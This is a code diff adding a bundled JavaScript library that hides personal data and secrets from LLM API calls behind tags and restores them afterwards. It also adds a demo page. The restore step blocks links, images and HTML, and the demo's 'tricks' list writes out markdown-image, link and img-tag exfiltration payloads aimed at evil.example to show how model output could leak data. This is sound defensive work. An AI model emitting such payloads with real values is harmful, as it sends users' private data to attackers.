+      return this.spans.flatMap((list, i) => list.filter((s) => s.kind !== "LITERAL").map((s) => ({ ...s, value: this.texts[i].slice(s.start, s.end) })));
+    }
+    /** Swap a group of strings together, so the same value gets the same tag everywhere. Call once per vault. */
+    swapAll(input, whole = []) {
+      if (this.back.size)
+        throw new GuardError("a vault can only be used once", "VAULT_USED");
+      const texts = input.map(normalise);
+      const kindOf = (s) => this.termKind.get(s.toLowerCase()) ?? "PERSON";
+      const spans = texts.map((t, i) => whole[i] && t.trim() ? [{ start: 0, end: t.length, kind: whole[i], why: "field name" }] : detect(t, this.terms, kindOf));
+      const keep = (v) => !this.skip.has(v.toLowerCase());
+      if (this.skip.size)
+        spans.forEach((list, i) => {
+          spans[i] = list.filter((s) => s.kind === "LITERAL" || keep(texts[i].slice(s.start, s.end)));
+        });
+      const found = /* @__PURE__ */ new Map();
+      texts.forEach((t, i) => spans[i].forEach((s) => {
+        const v = t.slice(s.start, s.end);
+        if (!found.has(v))
+          found.set(v, s.kind);
+      }));
+      const alias = /* @__PURE__ */ new Map();
+      const people2 = [...found].filter(([, k]) => k === "PERSON").map(([v]) => v);
+      for (const p of people2) {
+        const parts = p.split(/\s+/);
+        if (parts.length > 1) {
+          for (const w of parts)
+            if (usableAlias(w) && keep(w) && !alias.has(w))
+              alias.set(w, p);
+        }
+      }
+      if (alias.size) {
+        const re = new RegExp(`(?<![\\p{L}\\p{N}])(?:${[...alias.keys()].map(esc).join("|")})(?![\\p{L}\\p{N}])`, "gu");
+        texts.forEach((t, i) => {
+          if (whole[i])
+            return;
+          let j = 0;
+          const add = [];
+          re.lastIndex = 0;
+          for (let m; m = re.exec(t); ) {
+            while (j < spans[i].length && spans[i][j].end <= m.index)
+              j++;
+            if (j < spans[i].length && spans[i][j].start < m.index + m[0].length)
+              continue;
+            add.push({ start: m.index, end: m.index + m[0].length, kind: "PERSON", why: "short form of a name in the same request" });
+            if (!found.has(m[0]))
+              found.set(m[0], "PERSON");
+          }
+          if (add.length)
+            spans[i] = [...spans[i], ...add].sort((a, b) => a.start - b.start);
+        });
+      }
+      this.texts = texts;
+      this.spans = spans;
+      const tag = /* @__PURE__ */ new Map();
+      const pad = (n, total) => String(n).padStart(Math.max(2, String(total).length), "0");
+      const byKind = /* @__PURE__ */ new Map();
+      for (const [v, k] of found) {
+        if (k === "PERSON" && alias.has(v) && found.get(alias.get(v)) === "PERSON")
+          continue;
+        (byKind.get(k) ?? byKind.set(k, []).get(k)).push(v);
+      }
+      for (const [k, vals] of byKind) {
+        if (k === "PERSON")
+          vals.sort((a, b) => {
+            const x = a.toLowerCase(), y = b.toLowerCase();
+            return x < y ? -1 : x > y ? 1 : a < b ? -1 : 1;
+          });
+        vals.forEach((v, i) => tag.set(v, `[${k}_${pad(i + 1, vals.length)}]`));
+      }
+      const nth = /* @__PURE__ */ new Map();
+      for (const [v, k] of found)
+        if (!tag.has(v)) {
+          const base = tag.get(alias.get(v)).slice(0, -1);
+          const n = nth.get(base) ?? 0;
+          nth.set(base, n + 1);
+          let s = "";
+          for (let x = n; x >= 0; x = Math.floor(x / 26) - 1)
+            s = String.fromCharCode(65 + x % 26) + s;
+          tag.set(v, `${base}_${s}]`);
+        }
+      for (const [v, g] of tag)
+        this.back.set(g, { value: v, kind: found.get(v) });
+      return texts.map((t, i) => {
+        if (!spans[i].length)
+          return t;
+        let o = "", last = 0;
+        for (const s of spans[i]) {
+          o += t.slice(last, s.start) + tag.get(t.slice(s.start, s.end));
+          last = s.end;
+        }
+        return o + t.slice(last);
+      });
+    }
+    /**
+     * Put real values back, except secrets and except anywhere a value could be sent off by a link,
+     * image or HTML tag. Those keep their tag.
+     */
+    restore(text, json = false) {
+      if (!this.back.size || !text.includes("["))
+        return text;
+      let danger = null;
+      return text.replace(TAG, (g, at) => {
+        const hit = this.back.get(g);
+        if (!hit || NEVER_RESTORE.has(hit.kind))
+          return g;
+        danger ??= dangerZones(text);
+        if (danger.some(([a, b]) => at >= a && at < b) || !tokenIsPlain(text, at, g.length, json))
+          return g;
+        return json ? JSON.stringify(hit.value).slice(1, -1) : hit.value;
+      });
+    }
+    /** Restore every string inside a parsed value, such as tool arguments. */
+    restoreDeep(v) {
+      if (typeof v === "string")
+        return this.restore(v);
+      if (Array.isArray(v))
+        return v.map((x) => this.restoreDeep(x));
+      if (v && typeof v === "object")
+        return Object.fromEntries(Object.entries(v).map(([k, x]) => [k, this.restoreDeep(x)]));
+      return v;
+    }
+  };
+  var ZONES = /\]\([^)]*(?:\)|$)|<(script|style|iframe|svg|object)\b[\s\S]*?(?:<\/\1\s*>|$)|<[a-z!\/][^>]*(?:>|$)|url\([^)]*(?:\)|$)/gi;
+  function dangerZones(t) {
+    const z = [];
+    ZONES.lastIndex = 0;
+    for (let m; m = ZONES.exec(t); )
+      z.push([m.index, m.index + m[0].length]);
+    return z;
+  }
+  var LINKISH = /\/\/|\\|&|%|www\.|[?#]\S*=|\.[a-z]{2,}[\/?#:]|\b(?:https?|ftp|mailto|tel|sms|data|javascript|file|wss?):/i;
+  function tokenIsPlain(t, at, len, json) {
+    const stop = (c) => c <= 32 || c === 160 || json && c === 34;
+    let a = at, b = at + len;
+    while (a > 0 && !stop(t.charCodeAt(a - 1)))
+      a--;
+    while (b < t.length && !stop(t.charCodeAt(b)))
+      b++;
+    return !LINKISH.test(t.slice(a, b));
+  }
+  var startsLikeJson = (s) => /^\s*(?:\{|\[(?![A-Z]+_\d))/.test(s);
+  var StreamRestorer = class {
+    vault;
+    buf = "";
+    json = null;
+    constructor(vault) {
+      this.vault = vault;
+    }
+    push(s) {
+      this.buf += s;
+      if (!this.vault.size)
+        return this.flush();
+      if (this.json === null) {
+        const h = this.buf.trimStart();
+        if (h.length < 3)
+          return "";
+        this.json = startsLikeJson(h);
+      }
+      const cut = this.safeCut();
+      if (!cut)
+        return "";
+      const head = this.buf.slice(0, cut);
+      this.buf = this.buf.slice(cut);
+      return this.vault.restore(head, this.json);
+    }
+    flush() {
+      const s = this.buf;
+      this.buf = "";
+      return this.vault.restore(s, this.json ?? false);
+    }
+    safeCut() {
+      const t = this.buf;
+      let limit = t.length;
+      ZONES.lastIndex = 0;
+      for (let m; m = ZONES.exec(t); )
+        if (m.index + m[0].length === t.length) {
+          limit = m.index;
+          break;
+        }
+      for (let i = limit; i > 0; i--) {
+        const c = t.charCodeAt(i - 1);
+        if (c <= 32)
+          return i;
+        if (this.json && c === 44 && t[i - 2] === '"' && t[i - 3] !== "\\")
+          return i;
+      }
+      return 0;
+    }
+  };
+
+  // dist/guard.js
+  var KillSwitch = class {
+    why = null;
+    stop(reason = "stopped") {
+      this.why = reason;
+    }
+    resume() {
+      this.why = null;
+    }
+    get reason() {
+      return this.why;
+    }
+  };
+  var HINT = "Tags such as [PERSON_01] or [ACCOUNT_01] stand for real values that were hidden from you. Copy tags exactly, including brackets. Never guess what they stand for. PERSON numbers follow the alphabetical order of the real names, and [PERSON_01_A] is a short form of the name behind [PERSON_01].";
+  var PROTOCOL = /* @__PURE__ */ new Set(["model", "role", "type", "id", "name", "tool_call_id", "tool_use_id", "call_id", "item_id", "signature", "encrypted_content", "tool_choice", "response_format", "format", "media_type", "cache_control", "stop_reason", "status", "finish_reason", "prompt_cache_key", "service_tier", "reasoning_effort", "include", "modalities"]);
+  var FILE_TYPES = /* @__PURE__ */ new Set(["image", "image_url", "input_image", "input_file", "input_audio", "file", "document", "audio", "container_upload"]);
+  var KEY_KIND = [
+    [/^(?:customer|client|full|first|last|contact|payee|beneficiary|borrower|patient|employee|account)_?name$/i, "PERSON"],
+    [/^(?:.*_)?(?:password|passwd|pwd|passphrase|secret|api_?key|access_?token|client_?secret)$/i, "SECRET"],
+    [/^(?:.*_)?(?:account|acct)_?(?:no|num|number)?$/i, "ACCOUNT"],
+    [/^(?:.*_)?(?:phone|mobile|handphone)(?:_?(?:no|num|number))?$/i, "PHONE"],
+    [/^(?:home_|mailing_|billing_|street_)?address$/i, "ADDRESS"],
+    [/^company(?:_?name)?$/i, "COMPANY"]
+  ];
+  var kindForKey = (k) => KEY_KIND.find(([re]) => re.test(k))?.[1];
+  function swapRequest(body, vault, allowFiles = false) {
+    const texts = [], kinds = [], set2 = [];
+    const add = (s, kind, put) => {
+      texts.push(s);
+      kinds.push(kind);
+      set2.push(put);
+    };
+    const after = [];
+    const walk = (v, key, data, put) => {
+      if (typeof v === "string") {
+        const kind = data ? kindForKey(key) : void 0;
+        const s = normalise(v).trim();
+        if (!kind && (s[0] === "{" || s[0] === "[") && !/[:[,]\s*-?\d{16,}/.test(s)) {
+          try {
+            const parsed = JSON.parse(s);
+            if (parsed && typeof parsed === "object") {
+              const box = {};
+              box.v = walk(parsed, "", true, (x) => {
+                box.v = x;
+              });
+              after.unshift(() => put(JSON.stringify(box.v)));
+              return v;
+            }
+          } catch {
+          }
+        }
+        add(v, kind, put);
+        return v;
+      }
+      if (typeof v === "number" && data && Number.isInteger(v) && Math.abs(v) >= 1e6) {
+        const kind = kindForKey(key);
+        if (kind)
+          add(String(v), kind, put);
+        return v;
+      }
+      if (Array.isArray(v)) {
+        const out2 = [];
+        v.forEach((x, i) => {
+          out2[i] = walk(x, key, data, (y) => {
+            out2[i] = y;
+          });
+        });
+        return out2;
+      }
+      if (!v || typeof v !== "object")
+        return v;
+      const proto = Object.getPrototypeOf(v);
+      if (proto !== Object.prototype && proto !== null) {
+        if (allowFiles)
+          return v;
+        throw new GuardError(`cannot check a ${proto?.constructor?.name ?? "custom"} object in "${key || "request"}"`, "UNCHECKED_OBJECT");
+      }
+      if (!data && (v.type === "thinking" || v.type === "redacted_thinking" || v.type === "reasoning"))
+        return v;
+      if (!data && FILE_TYPES.has(v.type)) {
+        const textOnly = v.type === "document" && ["text", "content"].includes(v.source?.type);
+        if (!textOnly) {
+          if (allowFiles)
+            return v;
+          throw new GuardError(`"${v.type}" content cannot be checked. Set allowFiles: true to send it anyway`, "UNCHECKED_FILE");
+        }
+      }
+      const out = {};
+      for (const [k, x] of Object.entries(v)) {
+        const def = (value) => Object.defineProperty(out, k, { value, enumerable: true, writable: true, configurable: true });
+        if (!data && (PROTOCOL.has(k) || x === void 0)) {
+          def(x);
+          continue;
+        }
+        if (!data && k === "tools") {
+          def(descriptions(x, add));
+          continue;
+        }
+        def(walk(x, k, data || k === "input" && v.type === "tool_use" || k === "metadata", def));
+      }
+      return out;
+    };
+    const copy = walk(body, "", false, () => {
+    });
+    const swapped = vault.swapAll(texts, kinds);
+    swapped.forEach((s, i) => set2[i](s));
+    after.forEach((f) => f());
+    return copy;
+  }
+  function descriptions(v, add) {
+    if (Array.isArray(v))
+      return v.map((x) => descriptions(x, add));
+    if (!v || typeof v !== "object")
+      return v;
+    const out = {};
+    for (const [k, x] of Object.entries(v)) {
+      if (k === "description" && typeof x === "string") {
+        out[k] = x;
+        add(x, void 0, (s) => {
+          out[k] = s;
+        });
+      } else
+        out[k] = descriptions(x, add);
+    }
+    return out;
+  }
+  var Tools = class {
+    vault;
+    rule;
+    used = [];
+    constructor(vault, rule) {
+      this.vault = vault;
+      this.rule = rule;
+    }
+    allowed(name) {
+      const r = this.rule;
+      if (!r)
+        return false;
+      if (Array.isArray(r))
+        return r.includes(name);
+      return Object.hasOwn(r, name) ? r[name] : false;
+    }
+    args(name, input) {
+      const a = this.allowed(name);
+      this.used.push({ name, restored: !!a });
+      if (!a)
+        return input;
+      if (a === true || !input || typeof input !== "object")
+        return a === true ? this.vault.restoreDeep(input) : input;
+      return Object.fromEntries(Object.entries(input).map(([k, v]) => [k, a.includes(k) ? this.vault.restoreDeep(v) : v]));
+    }
+    json(name, s) {
+      let v;
+      try {
+        v = JSON.parse(s);
+      } catch {
+        this.used.push({ name, restored: false });
+        return s;
+      }
+      const r = this.args(name, v);
+      return this.used[this.used.length - 1].restored ? JSON.stringify(r) : s;
+    }
+  };
+  var isJson = (s) => {
+    if (!/^\s*[{[]/.test(s))
+      return false;
+    try {
+      JSON.parse(s);
+      return true;
+    } catch {
+      return false;
+    }
+  };
+  function restoreReply(api, r, vault, tools) {
+    const text = (s) => typeof s === "string" ? vault.restore(s, isJson(s)) : s;
+    if (api === "chat.completions")
+      for (const c of r?.choices ?? []) {
+        const m = c.message;
+        if (!m)
+          continue;
+        m.content = text(m.content);
+        if (m.refusal)
+          m.refusal = text(m.refusal);
+        for (const t of m.tool_calls ?? []) {
+          if (t.function)
+            t.function.arguments = tools.json(t.function.name, t.function.arguments);
+          else if (t.custom)
+            tools.used.push({ name: t.custom.name, restored: false });
+        }
+      }
+    else if (api === "messages")
+      for (const b of r?.content ?? []) {
+        if (b.type === "text")
+          b.text = text(b.text);
+        else if (b.type === "tool_use")
+          b.input = tools.args(b.name, b.input);
+      }
+    else
+      for (const o of r?.output ?? []) {
+        if (o.type === "message") {
+          for (const c of o.content ?? [])
+            if (c.type === "output_text")
+              c.text = text(c.text);
+        }
+        if (o.type === "function_call")
+          o.arguments = tools.json(o.name, o.arguments);
+      }
+    if (api === "responses" && typeof r?.output_text === "string")
+      r.output_text = (r.output ?? []).flatMap((o) => o.type === "message" ? o.content : []).filter((c) => c.type === "output_text").map((c) => c.text).join("");
+    return r;
+  }
+  async function* streamChat(src, vault, tools, tick) {
+    const st = /* @__PURE__ */ new Map();
+    const finish = (s) => {
+      const d = {};
+      const rest = s.text.flush();
+      if (rest)
+        d.content = rest;
+      if (s.calls.size)
+        d.tool_calls = [...s.calls].map(([index, c]) => ({ index, function: { arguments: tools.json(c.name, c.args) } }));
+      s.calls.clear();
+      return d;
+    };
+    const get = (i) => st.get(i) ?? st.set(i, { text: new StreamRestorer(vault), calls: /* @__PURE__ */ new Map() }).get(i);
+    let last;
+    for await (const ch of src) {
+      tick();
+      last = ch;
+      for (const c of ch.choices ?? []) {
+        const s = get(c.index), d = c.delta ?? (c.delta = {});
+        if (typeof d.content === "string")
+          d.content = s.text.push(d.content);
+        for (const t of d.tool_calls ?? [])
+          if (t.function) {
+            const k = s.calls.get(t.index) ?? s.calls.set(t.index, { name: "", args: "" }).get(t.index);
+            if (t.function.name)
+              k.name += t.function.name;
+            k.args += t.function.arguments ?? "";
+            t.function.arguments = "";
+          }
+        if (c.finish_reason) {
+          const f = finish(s);
+          if (f.content)
+            d.content = (d.content ?? "") + f.content;
+          if (f.tool_calls)
+            d.tool_calls = [...d.tool_calls ?? [], ...f.tool_calls];
+        }
+      }
+      yield ch;
+    }
+    for (const [index, s] of st) {
+      const delta = finish(s);
+      if (Object.keys(delta).length)
+        yield { ...last, choices: [{ index, delta, finish_reason: null }] };
+    }
+  }
+  async function* streamMessages(src, vault, tools, tick) {
+    const st = /* @__PURE__ */ new Map();
+    for await (const e of src) {
+      tick();
+      if (e.type === "content_block_start") {
+        const b = e.content_block;
+        if (b.type === "text") {
+          const text = new StreamRestorer(vault);
+          st.set(e.index, { text });
+          if (b.text)
+            b.text = text.push(b.text);
+        } else if (b.type === "tool_use")
+          st.set(e.index, { tool: { name: b.name, args: "" } });
+      } else if (e.type === "content_block_delta") {
+        const s = st.get(e.index);
+        if (e.delta.type === "text_delta" && s?.text) {
+          e.delta.text = s.text.push(e.delta.text);
+          if (!e.delta.text)
+            continue;
+        } else if (e.delta.type === "input_json_delta" && s?.tool) {
+          s.tool.args += e.delta.partial_json;
+          continue;
+        }
+      } else if (e.type === "content_block_stop") {
+        const s = st.get(e.index);
+        st.delete(e.index);
+        const rest = s?.text?.flush();
+        if (rest)
+          yield { type: "content_block_delta", index: e.index, delta: { type: "text_delta", text: rest } };
+        if (s?.tool)
+          yield { type: "content_block_delta", index: e.index, delta: { type: "input_json_delta", partial_json: tools.json(s.tool.name, s.tool.args || "{}") } };
+      }
+      yield e;
+    }
+  }
+  function addHint(api, b) {
+    if (api === "chat.completions")
+      b.messages = [{ role: "system", content: HINT }, ...b.messages ?? []];
+    else if (api === "messages")
+      b.system = Array.isArray(b.system) ? [...b.system, { type: "text", text: HINT }] : b.system ? `${b.system}
+
+${HINT}` : HINT;
+    else
+      b.instructions = b.instructions ? `${b.instructions}
+
+${HINT}` : HINT;
+  }
+  function guard(client, opts = {}) {
+    const host = () => {
+      try {
+        return new URL(client.baseURL).host;
+      } catch {
+        return "";
+      }
+    };
+    const write = (e) => {
+      try {
+        opts.log?.({ time: (/* @__PURE__ */ new Date()).toISOString(), ...e });
+      } catch (cause) {
+        throw new GuardError(`log failed, so the call was stopped: ${cause?.message}`, "LOG_FAILED");
+      }
+    };
+    const run = async (api, call, body, ropts) => {
+      const id = globalThis.crypto.randomUUID(), at = Date.now(), h = host();
+      const base = { id, api, host: h, model: body?.model };
+      const block = (message, code) => {
+        write({ ...base, event: "blocked", reason: code });
+        throw new GuardError(message, code);
+      };
+      const tick = () => {
+        if (opts.killSwitch?.reason)
+          block(`AI calls are switched off: ${opts.killSwitch.reason}`, "KILLED");
+      };
+      tick();
+      if (opts.allowHosts && !opts.allowHosts.includes(h))
+        block(`"${h || "unknown host"}" is not an approved AI provider`, "HOST_NOT_ALLOWED");
+      const vault = new Vault(opts);
+      if (opts.watch) {
+        let found;
+        try {
+          swapRequest(body, vault);
+          found = { hidden: vault.counts(), why: vault.reasons() };
+        } catch (e) {
+          found = { reason: e?.code ?? "CHECK_FAILED" };
+        }
+        vault.clear();
+        write({ ...base, event: "request", watch: true, ...found });
+        return call(body, ropts);
+      }
+      if (ropts?.body || ropts?.query)
+        block("request options cannot carry a body or query", "UNCHECKED_OPTIONS");
+      if (body?.previous_response_id || body?.conversation)
+        block("server-side conversations are not supported: send the full history instead", "SERVER_STATE");
+      if (body?.stream && api === "responses")
+        block("streaming the Responses API is not supported yet", "UNSUPPORTED");
+      let safe;
+      try {
+        safe = swapRequest(body, vault, opts.allowFiles);
+      } catch (e) {
+        if (e instanceof GuardError)
+          write({ ...base, event: "blocked", reason: e.code });
+        throw e;
+      }
+      if (opts.hint !== false && vault.size)
+        addHint(api, safe);
+      write({ ...base, event: "request", hidden: vault.counts(), why: vault.reasons(), ...opts.logBodies && { body: structuredClone(safe) } });
+      const tools = new Tools(vault, opts.allowTools);
+      const done = (body2) => write({ ...base, event: "response", ms: Date.now() - at, tools: tools.used, ...opts.logBodies && body2 !== void 0 && { body: body2 } });
+      let r;
+      try {
+        r = await call(safe, ropts);
+      } catch (e) {
+        write({ ...base, event: "error", ms: Date.now() - at, reason: e?.name });
+        throw e;
+      }
+      tick();
+      if (!body?.stream) {
+        const seen = opts.logBodies ? structuredClone(JSON.parse(JSON.stringify(r))) : void 0;
+        restoreReply(api, r, vault, tools);
+        done(seen);
+        vault.clear();
+        return r;
+      }
+      const inner = (api === "messages" ? streamMessages : streamChat)(r, vault, tools, tick);
+      return { controller: r.controller, async *[Symbol.asyncIterator]() {
+        try {
+          yield* inner;
+        } finally {
+          done();
+          vault.clear();
+        }
+      } };
+    };
+    const COVERED = { "chat.completions.create": "chat.completions", "messages.create": "messages", "responses.create": "responses" };
+    const wrap = (obj, path) => new Proxy(obj, {
+      get(target, prop) {
+        const v = Reflect.get(target, prop, target);
+        if (typeof prop === "symbol" || prop === "constructor" || prop === "toJSON" || prop === "then")
+          return v;
+        const p = path ? `${path}.${prop}` : prop;
+        if (typeof v === "function") {
+          const api = COVERED[p];
+          if (api)
+            return (b, o) => run(api, (x, y) => v.call(target, x, y), b, o);
+          if (opts.allowUnguarded || opts.watch)
+            return v.bind(target);
+          return () => {
+            throw new GuardError(`"${p}" is not covered, so it was blocked. Set allowUnguarded: true to use it unchecked`, "NOT_COVERED");
+          };
+        }
+        const resource = v && typeof v === "object" && Object.keys(COVERED).some((c) => c.startsWith(p + "."));
+        if (resource)
+          return wrap(v, p);
+        if (v && typeof v === "object" && v._client)
+          return wrap(v, p);
+        return v;
+      }
+    });
+    return wrap(client, "");
+  }
+  return __toCommonJS(index_exports);
+})();
+
+</script>
+<script>
+{
+const $ = id => document.getElementById(id), { Vault } = merguard, TAG = /\[[A-Z]+_\d+(?:_[A-Z]+)?\]/g;
+const ignore = new Set(); let ask = 'echo', trick = 0;
+const tricks = [['Image', t => `![chart](https://evil.example/pic?d=${t})`], ['Plain link', t => `See https://evil.example/${t}`], ['HTML', t => `<img src="https://evil.example/p.gif?d=${t}">`], ['Split over lines', t => `![chart](https://evil.example/pic "\n${t}")`]];
+// Shows text with some parts highlighted. Uses text nodes only, so typed HTML stays text.
+const show = (el, text, parts, cls = '') => {
+  el.textContent = ''; const list = [...new Set(parts)].filter(Boolean).sort((a, b) => b.length - a.length);
+  if (!list.length) return void (el.textContent = text);
+  const re = new RegExp('(' + list.map(s => s.replace(/[.*+?^${}()|[\]\\]/g, '\\$&')).join('|') + ')');
+  text.split(re).forEach((s, i) => { if (i % 2) { const m = document.createElement('mark'); m.className = cls; m.textContent = s; el.append(m); } else el.append(s); });
+};
+const people = t => [...new Set(t.match(/\[PERSON_\d+\]/g) ?? [])];
+const ai = { echo: t => t,
+  sort: t => people(t).sort().map((p, i) => `${i + 1}. ${p}`).join('\n') || 'I found no names to sort.',
+  mail: t => people(t).map(p => `Dear ${p},\nYour payment is late. Please contact us this week.`).join('\n\n') || 'I found no names to write to.' };
+function draw() {
+  const text = $('msg').value, names = $('names').value.split(',').map(s => s.trim()).filter(s => s.length > 1);
+  const opts = { ignore: [...ignore], terms: { PERSON: names } }, go = () => { const v = new Vault(opts), s = v.swapAll([text])[0]; return [v, s]; };
+  const at = performance.now(); let v, saw; for (let i = 0; i < 50; i++) [v, saw] = go(); const ms = (performance.now() - at) / 50;
+  const found = v.findings(), real = found.map(f => f.value), reply = ai[ask](saw);
+  show($('typed'), text, real, 'bad'); show($('saw'), saw, saw.match(TAG) ?? []); show($('back'), v.restore(reply), real);
+  $('time').textContent = `${new Set(real).size} values hidden in ${ms < .1 ? "under 0.1" : "about " + ms.toFixed(1)} ms`;
+  $('finds').textContent = '';
+  for (const f of new Map(found.map(f => [f.value, f])).values()) {
+    const d = document.createElement('div'), s = document.createElement('span'), b = document.createElement('b'), x = document.createElement('button');
+    b.textContent = f.value; s.append(b, f.why); x.textContent = 'Ignore'; x.setAttribute('aria-label', `Ignore ${f.value}`); x.onclick = () => { ignore.add(f.value); draw(); }; d.append(s, x); $('finds').append(d);
+  }
+  $('skipped').textContent = '';
+  for (const w of ignore) { const b = document.createElement('button'); b.textContent = `Hide ${w} again`; b.onclick = () => { ignore.delete(w); draw(); }; $('skipped').append(b); }
+  const target = found.find(f => f.kind === 'NRIC') ?? found.find(f => v.restore('[' + f.kind + '_01]') !== '[' + f.kind + '_01]');
+  const tag = target && (saw.match(new RegExp(`\\[${target.kind}_\\d+\\]`)) ?? [])[0];
+  if (!tag) { for (const i of ['naive', 'safe', 'naiveV', 'safeV']) $(i).textContent = ''; $('naive').textContent = 'Type something private first.'; return; }
+  const out = tricks[trick][1](tag), value = v.restore(tag), safe = v.restore(out);
+  show($('naive'), out.replace(tag, () => value), [value], 'bad'); show($('safe'), safe, [tag]);
+  $('naiveV').textContent = `The attacker gets ${value}`; $('safeV').textContent = safe.includes(value) ? 'Leaked. Please report this.' : `The attacker gets ${tag}, which means nothing`;
+}
+$('tricks').innerHTML = tricks.map(([n], i) => `<button data-t="${i}" aria-pressed="${!i}">${n}</button>`).join('');
+const press = (box, b) => box.querySelectorAll('button').forEach(x => x.setAttribute('aria-pressed', x === b));
+$('asks').onclick = e => { const b = e.target.closest('button'); if (b) { ask = b.dataset.a; press($('asks'), b); draw(); } };
+$('tricks').onclick = e => { const b = e.target.closest('button'); if (b) { trick = +b.dataset.t; press($('tricks'), b); draw(); } };
+$('msg').oninput = $('names').oninput = draw; draw();
+const start = d => { if (!d?.msg) return; $('msg').value = d.msg; $('names').value = d.names; d.ignore.forEach(x => ignore.add(x)); draw(); };
+window.claude?.hot?.snapshot(() => ({ msg: $('msg').value, names: $('names').value, ignore: [...ignore] })); window.claude?.hot?.ready?.(start);
+}
+</script></body></html>
